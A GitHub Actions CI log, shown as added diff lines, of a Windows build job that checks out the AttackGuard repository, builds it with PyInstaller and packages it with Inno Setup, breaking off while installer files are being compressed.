@@ -1,0 +1,452 @@
+﻿2026-12-08T09:54:59.3820833Z Current runner version: '2.338.2'
+2026-12-08T09:54:59.3850848Z ##[group]Runner Image Provisioner
+2026-12-08T09:54:59.3851529Z Hosted Compute Agent
+2026-12-08T09:54:59.3851984Z Version: 20261111.635
+2026-12-08T09:54:59.3852495Z Commit: b8a594ea514ff44cadb5342986c68b1eac6e22ed
+2026-12-08T09:54:59.3853328Z Build Date: 2026-11-11T01:49:01Z
+2026-12-08T09:54:59.3853940Z Worker ID: {2468ccef-a5e6-432a-9124-17f8788fb621}
+2026-12-08T09:54:59.3854779Z Region: centralus
+2026-12-08T09:54:59.3855389Z Cloud: Azure
+2026-12-08T09:54:59.3856018Z ##[endgroup]
+2026-12-08T09:54:59.3857909Z ##[group]Operating System
+2026-12-08T09:54:59.3858627Z Microsoft Windows Server 2025
+2026-12-08T09:54:59.3859329Z 10.0.26100
+2026-12-08T09:54:59.3859897Z Datacenter
+2026-12-08T09:54:59.3860454Z ##[endgroup]
+2026-12-08T09:54:59.3861371Z ##[group]Runner Image
+2026-12-08T09:54:59.3862036Z Image: windows-2025-vs2026
+2026-12-08T09:54:59.3862718Z Version: 20261129.326.1
+2026-12-08T09:54:59.3864455Z Included Software: https://github.com/actions/runner-images/blob/win25-vs2026/20261129.326/images/windows/Windows2025-VS2026-Readme.md
+2026-12-08T09:54:59.3866589Z Image Release: https://github.com/actions/runner-images/releases/tag/win25-vs2026%2F20261129.326
+2026-12-08T09:54:59.3867750Z ##[endgroup]
+2026-12-08T09:54:59.3869044Z ##[group]GITHUB_TOKEN Permissions
+2026-12-08T09:54:59.3871104Z Contents: write
+2026-12-08T09:54:59.3871882Z Metadata: read
+2026-12-08T09:54:59.3872424Z ##[endgroup]
+2026-12-08T09:54:59.3874822Z Secret source: Actions
+2026-12-08T09:54:59.3875807Z Cache mode: write
+2026-12-08T09:54:59.3876690Z Prepare workflow directory
+2026-12-08T09:54:59.4278540Z Prepare all required actions
+2026-12-08T09:54:59.4364008Z Getting action download info
+2026-12-08T09:54:59.6738767Z Download action repository 'actions/checkout@v4' (SHA:11d5960a326750d5838078e36cf38b85af677262)
+2026-12-08T09:54:59.8731311Z Download action repository 'actions/setup-python@v5' (SHA:a26af69be951a213d495a4c3e4e4022e16d87065)
+2026-12-08T09:55:00.0671296Z Download action repository 'actions/upload-artifact@v4' (SHA:ea165f8d65b6e75b540449e92b4886f43607fa02)
+2026-12-08T09:55:00.3529367Z Complete job name: windows
+2026-12-08T09:55:00.5032233Z ##[group]Run actions/checkout@v4
+2026-12-08T09:55:00.5033115Z with:
+2026-12-08T09:55:00.5033453Z   repository: hksit/AttackGuard
+2026-12-08T09:55:00.5036918Z   token: ***
+2026-12-08T09:55:00.5037271Z   ssh-strict: true
+2026-12-08T09:55:00.5037639Z   ssh-user: git
+2026-12-08T09:55:00.5037982Z   persist-credentials: true
+2026-12-08T09:55:00.5038359Z   clean: true
+2026-12-08T09:55:00.5038700Z   sparse-checkout-cone-mode: true
+2026-12-08T09:55:00.5039104Z   fetch-depth: 1
+2026-12-08T09:55:00.5039427Z   fetch-tags: false
+2026-12-08T09:55:00.5039767Z   show-progress: true
+2026-12-08T09:55:00.5040100Z   lfs: false
+2026-12-08T09:55:00.5040421Z   submodules: false
+2026-12-08T09:55:00.5040771Z   set-safe-directory: true
+2026-12-08T09:55:00.5041175Z   allow-unsafe-pr-checkout: false
+2026-12-08T09:55:00.5041811Z ##[endgroup]
+2026-12-08T09:55:00.6234774Z Syncing repository: hksit/AttackGuard
+2026-12-08T09:55:00.6238653Z ##[group]Getting Git version info
+2026-12-08T09:55:00.6239363Z Working directory is 'D:\a\AttackGuard\AttackGuard'
+2026-12-08T09:55:00.7167740Z [command]"C:\Program Files\Git\bin\git.exe" version
+2026-12-08T09:55:01.2385065Z git version 2.56.1.windows.1
+2026-12-08T09:55:01.2431800Z ##[endgroup]
+2026-12-08T09:55:01.2449837Z Temporarily overriding HOME='D:\a\_temp\3b1f473b-3f5c-4117-9271-b90ad46fd623' before making global git config changes
+2026-12-08T09:55:01.2451127Z Adding repository directory to the temporary git global config as a safe directory
+2026-12-08T09:55:01.2458405Z [command]"C:\Program Files\Git\bin\git.exe" config --global --add safe.directory D:\a\AttackGuard\AttackGuard
+2026-12-08T09:55:01.6437516Z Deleting the contents of 'D:\a\AttackGuard\AttackGuard'
+2026-12-08T09:55:01.6450321Z ##[group]Initializing the repository
+2026-12-08T09:55:01.6452718Z [command]"C:\Program Files\Git\bin\git.exe" init D:\a\AttackGuard\AttackGuard
+2026-12-08T09:55:01.9389001Z Initialized empty Git repository in D:/a/AttackGuard/AttackGuard/.git/
+2026-12-08T09:55:01.9436296Z [command]"C:\Program Files\Git\bin\git.exe" remote add origin https://github.com/hksit/AttackGuard
+2026-12-08T09:55:01.9974698Z ##[endgroup]
+2026-12-08T09:55:01.9975944Z ##[group]Disabling automatic garbage collection
+2026-12-08T09:55:01.9981690Z [command]"C:\Program Files\Git\bin\git.exe" config --local gc.auto 0
+2026-12-08T09:55:02.0290519Z ##[endgroup]
+2026-12-08T09:55:02.0291719Z ##[group]Setting up auth
+2026-12-08T09:55:02.0299932Z [command]"C:\Program Files\Git\bin\git.exe" config --local --name-only --get-regexp core\.sshCommand
+2026-12-08T09:55:02.0609967Z [command]"C:\Program Files\Git\bin\git.exe" submodule foreach --recursive "sh -c \"git config --local --name-only --get-regexp 'core\.sshCommand' && git config --local --unset-all 'core.sshCommand' || :\""
+2026-12-08T09:55:03.5045135Z [command]"C:\Program Files\Git\bin\git.exe" config --local --name-only --get-regexp http\.https\:\/\/github\.com\/\.extraheader
+2026-12-08T09:55:03.5353524Z [command]"C:\Program Files\Git\bin\git.exe" submodule foreach --recursive "sh -c \"git config --local --name-only --get-regexp 'http\.https\:\/\/github\.com\/\.extraheader' && git config --local --unset-all 'http.https://github.com/.extraheader' || :\""
+2026-12-08T09:55:03.9927180Z [command]"C:\Program Files\Git\bin\git.exe" config --local --name-only --get-regexp ^includeIf\.gitdir:
+2026-12-08T09:55:04.0238390Z [command]"C:\Program Files\Git\bin\git.exe" submodule foreach --recursive "git config --local --show-origin --name-only --get-regexp remote.origin.url"
+2026-12-08T09:55:04.4837264Z [command]"C:\Program Files\Git\bin\git.exe" config --local http.https://github.com/.extraheader "AUTHORIZATION: basic ***"
+2026-12-08T09:55:04.5143160Z ##[endgroup]
+2026-12-08T09:55:04.5143757Z ##[group]Fetching the repository
+2026-12-08T09:55:04.5153754Z [command]"C:\Program Files\Git\bin\git.exe" -c protocol.version=2 fetch --no-tags --prune --no-recurse-submodules --depth=1 origin +98cf433cfb67430f2c653acc1afdddc307364c35:refs/remotes/origin/main
+2026-12-08T09:55:06.5152035Z From https://github.com/hksit/AttackGuard
+2026-12-08T09:55:06.5152619Z  * [new ref]         98cf433cfb67430f2c653acc1afdddc307364c35 -> origin/main
+2026-12-08T09:55:06.5186259Z ##[endgroup]
+2026-12-08T09:55:06.5186664Z ##[group]Determining the checkout info
+2026-12-08T09:55:06.5188718Z ##[endgroup]
+2026-12-08T09:55:06.5196393Z [command]"C:\Program Files\Git\bin\git.exe" sparse-checkout disable
+2026-12-08T09:55:06.5593310Z [command]"C:\Program Files\Git\bin\git.exe" config --local --unset-all extensions.worktreeConfig
+2026-12-08T09:55:06.5898686Z ##[group]Checking out the ref
+2026-12-08T09:55:06.5908357Z [command]"C:\Program Files\Git\bin\git.exe" checkout --progress --force -B main refs/remotes/origin/main
+2026-12-08T09:55:06.6923535Z Switched to a new branch 'main'
+2026-12-08T09:55:06.6940537Z branch 'main' set up to track 'origin/main'.
+2026-12-08T09:55:06.6979183Z ##[endgroup]
+2026-12-08T09:55:06.7360908Z [command]"C:\Program Files\Git\bin\git.exe" log -1 --format=%H
+2026-12-08T09:55:06.7638721Z 98cf433cfb67430f2c653acc1afdddc307364c35
+2026-12-08T09:55:06.8090432Z ##[group]Run actions/setup-python@v5
+2026-12-08T09:55:06.8090734Z with:
+2026-12-08T09:55:06.8090921Z   python-version: 3.12
+2026-12-08T09:55:06.8091099Z   check-latest: false
+2026-12-08T09:55:06.8093008Z   token: ***
+2026-12-08T09:55:06.8093169Z   update-environment: true
+2026-12-08T09:55:06.8093352Z   allow-prereleases: false
+2026-12-08T09:55:06.8093536Z   freethreaded: false
+2026-12-08T09:55:06.8093733Z ##[endgroup]
+2026-12-08T09:55:06.9364631Z ##[group]Installed versions
+2026-12-08T09:55:06.9525105Z (node:9752) [DEP0040] DeprecationWarning: The `punycode` module is deprecated. Please use a userland alternative instead.
+2026-12-08T09:55:06.9525684Z (Use `node --trace-deprecation ...` to show where the warning was created)
+2026-12-08T09:55:06.9527184Z Successfully set up CPython (3.12.10)
+2026-12-08T09:55:06.9528631Z ##[endgroup]
+2026-12-08T09:55:06.9768460Z ##[group]Run if (-not (Test-Path "${env:ProgramFiles(x86)}\Inno Setup 6\ISCC.exe")) { choco install innosetup -y --no-progress }
+2026-12-08T09:55:06.9769223Z [36;1mif (-not (Test-Path "${env:ProgramFiles(x86)}\Inno Setup 6\ISCC.exe")) { choco install innosetup -y --no-progress }[0m
+2026-12-08T09:55:07.0256402Z shell: C:\Program Files\PowerShell\7\pwsh.EXE -command ". '{0}'"
+2026-12-08T09:55:07.0256739Z env:
+2026-12-08T09:55:07.0256975Z   pythonLocation: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:07.0257368Z   PKG_CONFIG_PATH: C:\hostedtoolcache\windows\Python\3.12.10\x64/lib/pkgconfig
+2026-12-08T09:55:07.0257734Z   Python_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:07.0258042Z   Python2_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:07.0258356Z   Python3_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:07.0258630Z ##[endgroup]
+2026-12-08T09:55:07.4246016Z ##[group]Run packaging\windows\build-windows.ps1
+2026-12-08T09:55:07.4246393Z [36;1mpackaging\windows\build-windows.ps1[0m
+2026-12-08T09:55:07.4304614Z shell: C:\Program Files\PowerShell\7\pwsh.EXE -command ". '{0}'"
+2026-12-08T09:55:07.4304897Z env:
+2026-12-08T09:55:07.4305123Z   pythonLocation: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:07.4305480Z   PKG_CONFIG_PATH: C:\hostedtoolcache\windows\Python\3.12.10\x64/lib/pkgconfig
+2026-12-08T09:55:07.4305822Z   Python_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:07.4306123Z   Python2_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:07.4306415Z   Python3_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:07.4306654Z ##[endgroup]
+2026-12-08T09:55:19.9888431Z 526 INFO: PyInstaller: 6.22.3, contrib hooks: 2026.11
+2026-12-08T09:55:19.9889823Z 526 INFO: Python: 3.12.10
+2026-12-08T09:55:20.0081965Z 545 INFO: Platform: Windows-2025Server-10.0.26100-SP0
+2026-12-08T09:55:20.0082565Z 545 INFO: Python environment: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T09:55:20.0151901Z 551 INFO: Module search paths (PYTHONPATH):
+2026-12-08T09:55:20.0152336Z ['D:\\a\\AttackGuard\\AttackGuard',
+2026-12-08T09:55:20.0152628Z  'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\python312.zip',
+2026-12-08T09:55:20.0152951Z  'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\DLLs',
+2026-12-08T09:55:20.0153235Z  'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib',
+2026-12-08T09:55:20.0153515Z  'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64',
+2026-12-08T09:55:20.0153819Z  'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages',
+2026-12-08T09:55:20.0154113Z  'D:\\a\\AttackGuard\\AttackGuard\\packaging',
+2026-12-08T09:55:20.0154411Z  'D:\\a\\AttackGuard\\AttackGuard']
+2026-12-08T09:55:20.2081635Z 746 INFO: Appending 'datas' from .spec
+2026-12-08T09:55:20.2086978Z 746 INFO: checking Analysis
+2026-12-08T09:55:20.2087743Z 746 INFO: Building Analysis because Analysis-00.toc is non existent
+2026-12-08T09:55:20.2088670Z 746 INFO: Looking for Python shared library...
+2026-12-08T09:55:20.2089335Z 746 INFO: Using Python shared library: C:\hostedtoolcache\windows\Python\3.12.10\x64\python312.dll
+2026-12-08T09:55:20.2090260Z 746 INFO: Running Analysis Analysis-00.toc
+2026-12-08T09:55:20.2090622Z 746 INFO: Target bytecode optimization level: 0
+2026-12-08T09:55:20.2090996Z 746 INFO: Initializing module dependency graph...
+2026-12-08T09:55:20.2113789Z 749 INFO: Initializing module graph hook caches...
+2026-12-08T09:55:20.2232023Z 759 INFO: Analyzing modules for base_library.zip ...
+2026-12-08T09:55:21.2689195Z 1806 INFO: Processing standard module hook 'hook-encodings.py' from 'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages\\PyInstaller\\hooks'
+2026-12-08T09:55:21.5977279Z 2135 INFO: Processing standard module hook 'hook-math.py' from 'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages\\PyInstaller\\hooks'
+2026-12-08T09:55:22.6886138Z 3226 INFO: Processing standard module hook 'hook-pickle.py' from 'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages\\PyInstaller\\hooks'
+2026-12-08T09:55:23.8718868Z 4408 INFO: Processing standard module hook 'hook-heapq.py' from 'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages\\PyInstaller\\hooks'
+2026-12-08T09:55:24.3685492Z 4906 INFO: Caching module dependency graph...
+2026-12-08T09:55:24.3986196Z 4936 INFO: Analyzing D:\a\AttackGuard\AttackGuard\packaging\entry.py
+2026-12-08T09:55:24.7853225Z 5322 INFO: Processing standard module hook 'hook-platform.py' from 'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages\\PyInstaller\\hooks'
+2026-12-08T09:55:24.8443491Z 5381 INFO: Processing standard module hook 'hook-xml.py' from 'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages\\PyInstaller\\hooks'
+2026-12-08T09:55:24.8637899Z 5400 INFO: Processing standard module hook 'hook-xml.etree.cElementTree.py' from 'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages\\PyInstaller\\hooks'
+2026-12-08T09:55:24.8816099Z 5419 INFO: Processing standard module hook 'hook-sqlite3.py' from 'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages\\PyInstaller\\hooks'
+2026-12-08T09:55:25.3726103Z 5910 INFO: Processing standard module hook 'hook-webbrowser.py' from 'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages\\PyInstaller\\hooks'
+2026-12-08T09:55:25.4039051Z 5942 INFO: Processing module hooks (post-graph stage)...
+2026-12-08T09:55:25.4776431Z 6015 INFO: Performing binary vs. data reclassification (11 entries)
+2026-12-08T09:55:25.4793689Z 6017 INFO: Looking for ctypes DLLs
+2026-12-08T09:55:25.4825948Z 6021 INFO: Analyzing run-time hooks ...
+2026-12-08T09:55:25.4835117Z 6021 INFO: Including run-time hook 'pyi_rth_inspect.py' from 'C:\\hostedtoolcache\\windows\\Python\\3.12.10\\x64\\Lib\\site-packages\\PyInstaller\\hooks\\rthooks'
+2026-12-08T09:55:25.4879629Z 6025 INFO: Creating base_library.zip...
+2026-12-08T09:55:25.5039993Z 6041 INFO: Looking for dynamic libraries
+2026-12-08T09:55:25.6251846Z 6162 INFO: Extra DLL search directories (AddDllDirectory): []
+2026-12-08T09:55:25.6252406Z 6162 INFO: Extra DLL search directories (PATH): []
+2026-12-08T09:55:27.6762218Z 8213 INFO: Warnings written to D:\a\AttackGuard\AttackGuard\build\attackguard.generated\warn-attackguard.generated.txt
+2026-12-08T09:55:27.6907375Z 8227 INFO: Graph cross-reference written to D:\a\AttackGuard\AttackGuard\build\attackguard.generated\xref-attackguard.generated.html
+2026-12-08T09:55:27.7079595Z 8245 INFO: checking PYZ
+2026-12-08T09:55:27.7080071Z 8245 INFO: Building PYZ because PYZ-00.toc is non existent
+2026-12-08T09:55:27.7080765Z 8245 INFO: Building PYZ (ZlibArchive) D:\a\AttackGuard\AttackGuard\build\attackguard.generated\PYZ-00.pyz
+2026-12-08T09:55:27.8944721Z 8431 INFO: Building PYZ (ZlibArchive) D:\a\AttackGuard\AttackGuard\build\attackguard.generated\PYZ-00.pyz completed successfully.
+2026-12-08T09:55:27.9422668Z 8480 INFO: checking PKG
+2026-12-08T09:55:27.9423084Z 8480 INFO: Building PKG because PKG-00.toc is non existent
+2026-12-08T09:55:27.9423388Z 8480 INFO: Building PKG (CArchive) attackguard.pkg
+2026-12-08T09:55:27.9527328Z 8491 INFO: Building PKG (CArchive) attackguard.pkg completed successfully.
+2026-12-08T09:55:27.9533186Z 8491 INFO: Bootloader C:\hostedtoolcache\windows\Python\3.12.10\x64\Lib\site-packages\PyInstaller\bootloader\Windows-64bit-intel\run.exe
+2026-12-08T09:55:27.9534066Z 8491 INFO: checking EXE
+2026-12-08T09:55:27.9534520Z 8491 INFO: Building EXE because EXE-00.toc is non existent
+2026-12-08T09:55:27.9535047Z 8491 INFO: Building EXE from EXE-00.toc
+2026-12-08T09:55:27.9536076Z 8491 INFO: Copying bootloader EXE to D:\a\AttackGuard\AttackGuard\build\attackguard.generated\attackguard.exe
+2026-12-08T09:55:27.9554128Z 8493 INFO: Copying icon to EXE
+2026-12-08T09:55:27.9570572Z 8495 INFO: Copying version information to EXE
+2026-12-08T09:55:27.9603506Z 8498 INFO: Copying 0 resources to EXE
+2026-12-08T09:55:27.9603818Z 8498 INFO: Embedding manifest in EXE
+2026-12-08T09:55:27.9617534Z 8500 INFO: Appending PKG archive to EXE
+2026-12-08T09:55:27.9628373Z 8500 INFO: Fixing EXE headers
+2026-12-08T09:55:28.0499929Z 8587 INFO: Building EXE from EXE-00.toc completed successfully.
+2026-12-08T09:55:28.0514188Z 8589 INFO: checking COLLECT
+2026-12-08T09:55:28.0515051Z 8589 INFO: Building COLLECT because COLLECT-00.toc is non existent
+2026-12-08T09:55:28.0517033Z 8589 INFO: Building COLLECT COLLECT-00.toc
+2026-12-08T09:55:28.2216968Z 8759 INFO: Building COLLECT COLLECT-00.toc completed successfully.
+2026-12-08T09:55:28.2230685Z 8760 INFO: Build complete! The results are available in: D:\a\AttackGuard\AttackGuard\dist
+2026-12-08T09:55:29.1610201Z Inno Setup 6 Command-Line Compiler
+2026-12-08T09:55:29.1610719Z Copyright (C) 1997-2026 Jordan Russell. All rights reserved.
+2026-12-08T09:55:29.1612596Z Portions Copyright (C) 2000-2026 Martijn Laan. All rights reserved.
+2026-12-08T09:55:29.1613259Z Portions Copyright (C) 2001-2004 Alex Yackimoff. All rights reserved.
+2026-12-08T09:55:29.1613781Z https://www.innosetup.com
+2026-12-08T09:55:29.1613976Z 
+2026-12-08T09:55:29.2921873Z Compiler engine version: Inno Setup 6.7.1
+2026-12-08T09:55:29.2922333Z Non-commercial use only
+2026-12-08T09:55:29.2922512Z 
+2026-12-08T09:55:29.4153835Z Preprocessing
+2026-12-08T09:55:29.4155672Z    Reading file: C:\Program Files (x86)\Inno Setup 6\ISPPBuiltins.iss
+2026-12-08T09:55:29.4232839Z Parsing [Setup] section, line 10
+2026-12-08T09:55:29.4233195Z Parsing [Setup] section, line 11
+2026-12-08T09:55:29.4233497Z Parsing [Setup] section, line 12
+2026-12-08T09:55:29.4233789Z Parsing [Setup] section, line 13
+2026-12-08T09:55:29.4234018Z Parsing [Setup] section, line 14
+2026-12-08T09:55:29.4234257Z Parsing [Setup] section, line 15
+2026-12-08T09:55:29.4234485Z Parsing [Setup] section, line 16
+2026-12-08T09:55:29.4234783Z Parsing [Setup] section, line 17
+2026-12-08T09:55:29.4235024Z Parsing [Setup] section, line 18
+2026-12-08T09:55:29.4235258Z Parsing [Setup] section, line 19
+2026-12-08T09:55:29.4235855Z Parsing [Setup] section, line 20
+2026-12-08T09:55:29.4236236Z Parsing [Setup] section, line 21
+2026-12-08T09:55:29.4236510Z Parsing [Setup] section, line 22
+2026-12-08T09:55:29.4236768Z Parsing [Setup] section, line 23
+2026-12-08T09:55:29.4237026Z Parsing [Setup] section, line 24
+2026-12-08T09:55:29.4237290Z Parsing [Setup] section, line 25
+2026-12-08T09:55:29.4237624Z Parsing [Setup] section, line 26
+2026-12-08T09:55:29.4237898Z Parsing [Setup] section, line 27
+2026-12-08T09:55:29.4238200Z Parsing [Setup] section, line 28
+2026-12-08T09:55:29.4238511Z Parsing [Setup] section, line 29
+2026-12-08T09:55:29.4238797Z Parsing [Setup] section, line 30
+2026-12-08T09:55:29.4239091Z Parsing [Setup] section, line 31
+2026-12-08T09:55:29.4239393Z Parsing [Setup] section, line 32
+2026-12-08T09:55:29.4239698Z Parsing [Setup] section, line 33
+2026-12-08T09:55:29.4240015Z Parsing [Setup] section, line 34
+2026-12-08T09:55:29.4240317Z Reading file (LicenseFile)
+2026-12-08T09:55:29.4240592Z Reading file (WizardImageFile)
+2026-12-08T09:55:29.4240892Z Reading file (WizardSmallImageFile)
+2026-12-08T09:55:29.4241189Z Preparing Setup program executable
+2026-12-08T09:55:29.7399465Z    Verification successful
+2026-12-08T09:55:29.7433594Z    Updating icons (Setup.e32)
+2026-12-08T09:55:29.7892177Z    Updating version info (Setup.e32)
+2026-12-08T09:55:29.7905338Z Determining language code pages
+2026-12-08T09:55:29.7905755Z    Reading file: C:\Program Files (x86)\Inno Setup 6\Default.isl
+2026-12-08T09:55:29.7982692Z    Messages in script file
+2026-12-08T09:55:29.7983461Z Reading default messages from Default.isl
+2026-12-08T09:55:29.7987590Z Parsing [LangOptions], [Messages], and [CustomMessages] sections
+2026-12-08T09:55:29.7988080Z    Reading file: C:\Program Files (x86)\Inno Setup 6\Default.isl
+2026-12-08T09:55:29.7989999Z    Messages in script file
+2026-12-08T09:55:29.7990907Z Reading [Code] section
+2026-12-08T09:55:29.7991483Z Parsing [Tasks] section, line 41
+2026-12-08T09:55:29.7991901Z Parsing [Tasks] section, line 42
+2026-12-08T09:55:29.7992221Z Parsing [Dirs] section, line 53
+2026-12-08T09:55:29.7992525Z Parsing [Dirs] section, line 54
+2026-12-08T09:55:29.7992828Z Parsing [Icons] section, line 57
+2026-12-08T09:55:29.7993145Z Parsing [Icons] section, line 58
+2026-12-08T09:55:29.7993456Z Parsing [Icons] section, line 59
+2026-12-08T09:55:29.7993765Z Parsing [Icons] section, line 60
+2026-12-08T09:55:29.7994073Z Parsing [Icons] section, line 61
+2026-12-08T09:55:29.7994376Z Parsing [Registry] section, line 64
+2026-12-08T09:55:29.7994681Z Parsing [Run] section, line 67
+2026-12-08T09:55:29.7994956Z Parsing [Run] section, line 69
+2026-12-08T09:55:29.7995230Z Parsing [Run] section, line 70
+2026-12-08T09:55:29.7995486Z Parsing [Run] section, line 71
+2026-12-08T09:55:29.7995758Z Parsing [Run] section, line 72
+2026-12-08T09:55:29.7996289Z Parsing [Run] section, line 73
+2026-12-08T09:55:29.7996591Z Parsing [Run] section, line 74
+2026-12-08T09:55:29.7996856Z Parsing [Run] section, line 75
+2026-12-08T09:55:29.7997127Z Parsing [Run] section, line 76
+2026-12-08T09:55:29.7997404Z Parsing [Run] section, line 77
+2026-12-08T09:55:29.7997674Z Parsing [Run] section, line 78
+2026-12-08T09:55:29.7997973Z Parsing [UninstallRun] section, line 81
+2026-12-08T09:55:29.7998322Z Parsing [UninstallRun] section, line 82
+2026-12-08T09:55:29.7998658Z Parsing [UninstallRun] section, line 83
+2026-12-08T09:55:29.7999000Z Parsing [UninstallRun] section, line 84
+2026-12-08T09:55:29.7999323Z Parsing [Files] section, line 45
+2026-12-08T09:55:29.8004588Z Parsing [Files] section, line 46
+2026-12-08T09:55:29.8005335Z Parsing [Files] section, line 47
+2026-12-08T09:55:29.8005917Z Parsing [Files] section, line 48
+2026-12-08T09:55:29.8006569Z Parsing [Files] section, line 49
+2026-12-08T09:55:29.8007165Z Parsing [Files] section, line 50
+2026-12-08T09:55:29.8007748Z Compiling [Code] section
+2026-12-08T09:55:29.8043688Z Creating setup files
+2026-12-08T09:55:29.8701715Z    Verification successful
+2026-12-08T09:55:29.8710211Z    Updating icons (Setup.exe)
+2026-12-08T09:55:29.8735261Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\attackguard.exe
+2026-12-08T09:55:29.8953327Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-console-l1-1-0.dll
+2026-12-08T09:55:29.8956066Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-datetime-l1-1-0.dll
+2026-12-08T09:55:29.8958723Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-debug-l1-1-0.dll
+2026-12-08T09:55:29.8961234Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-errorhandling-l1-1-0.dll
+2026-12-08T09:55:29.8963911Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-fibers-l1-1-0.dll
+2026-12-08T09:55:29.8966417Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-fibers-l1-1-1.dll
+2026-12-08T09:55:29.8969130Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-file-l1-1-0.dll
+2026-12-08T09:55:29.8972118Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-file-l1-2-0.dll
+2026-12-08T09:55:29.8974624Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-file-l2-1-0.dll
+2026-12-08T09:55:29.8977244Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-handle-l1-1-0.dll
+2026-12-08T09:55:29.8979849Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-heap-l1-1-0.dll
+2026-12-08T09:55:29.8982446Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-interlocked-l1-1-0.dll
+2026-12-08T09:55:29.8985021Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-kernel32-legacy-l1-1-1.dll
+2026-12-08T09:55:29.8987675Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-libraryloader-l1-1-0.dll
+2026-12-08T09:55:29.8990278Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-localization-l1-2-0.dll
+2026-12-08T09:55:29.8992821Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-memory-l1-1-0.dll
+2026-12-08T09:55:29.8995605Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-namedpipe-l1-1-0.dll
+2026-12-08T09:55:29.8997864Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-processenvironment-l1-1-0.dll
+2026-12-08T09:55:29.9000370Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-processthreads-l1-1-0.dll
+2026-12-08T09:55:29.9002910Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-processthreads-l1-1-1.dll
+2026-12-08T09:55:29.9005294Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-profile-l1-1-0.dll
+2026-12-08T09:55:29.9007932Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-rtlsupport-l1-1-0.dll
+2026-12-08T09:55:29.9010653Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-string-l1-1-0.dll
+2026-12-08T09:55:29.9013115Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-synch-l1-1-0.dll
+2026-12-08T09:55:29.9015641Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-synch-l1-2-0.dll
+2026-12-08T09:55:29.9018204Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-sysinfo-l1-1-0.dll
+2026-12-08T09:55:29.9020589Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-sysinfo-l1-2-0.dll
